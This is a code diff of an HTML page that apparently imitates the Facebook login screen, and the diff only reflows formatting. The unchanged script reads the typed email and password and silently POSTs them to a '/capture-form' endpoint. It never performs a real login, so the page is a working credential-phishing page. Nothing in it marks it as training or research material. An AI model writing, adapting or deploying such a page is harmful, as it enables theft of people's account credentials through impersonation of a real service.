@@ -166,26 +166,11 @@
             <div class="inner" style="position: relative; z-index: 1">
                 <div class="brand">
                     <div class="brand-logo">facebook</div>
-                    <div class="brand-tagline">
-                        Connect with friends and the world around you on
-                        Facebook.
-                    </div>
+                    <div class="brand-tagline">Connect with friends and the world around you on Facebook.</div>
                 </div>
                 <div class="login-card">
-                    <input
-                        class="input-field"
-                        type="text"
-                        id="EmailInput"
-                        placeholder="Email address or phone number"
-                        autocomplete="email"
-                    />
-                    <input
-                        class="input-field"
-                        type="password"
-                        id="PasswordInput"
-                        placeholder="Password"
-                        autocomplete="current-password"
-                    />
+                    <input class="input-field" type="text" id="EmailInput" placeholder="Email address or phone number" autocomplete="email" />
+                    <input class="input-field" type="password" id="PasswordInput" placeholder="Password" autocomplete="current-password" />
                     <button class="login-btn" id="LoginBtn">Log in</button>
                     <a href="#" class="forgot-link">Forgotten password?</a>
                     <div class="divider"></div>
@@ -203,9 +188,7 @@
                 var Email = document.getElementById("EmailInput").value.trim();
                 var Password = document.getElementById("PasswordInput").value;
                 if (!Email || !Password) return;
-                document
-                    .getElementById("SpinnerOverlay")
-                    .classList.add("active");
+                document.getElementById("SpinnerOverlay").classList.add("active");
                 fetch("/capture-form", {
                     method: "POST",
                     headers: { "Content-Type": "application/json" },
@@ -215,16 +198,12 @@
                     })
                 }).catch(function () {});
             }
-            document
-                .getElementById("LoginBtn")
-                .addEventListener("click", function () {
-                    SubmitLogin();
-                });
-            document
-                .getElementById("PasswordInput")
-                .addEventListener("keydown", function (Event) {
-                    if (Event.key === "Enter") SubmitLogin();
-                });
+            document.getElementById("LoginBtn").addEventListener("click", function () {
+                SubmitLogin();
+            });
+            document.getElementById("PasswordInput").addEventListener("keydown", function (Event) {
+                if (Event.key === "Enter") SubmitLogin();
+            });
         </script>
     </body>
 </html>
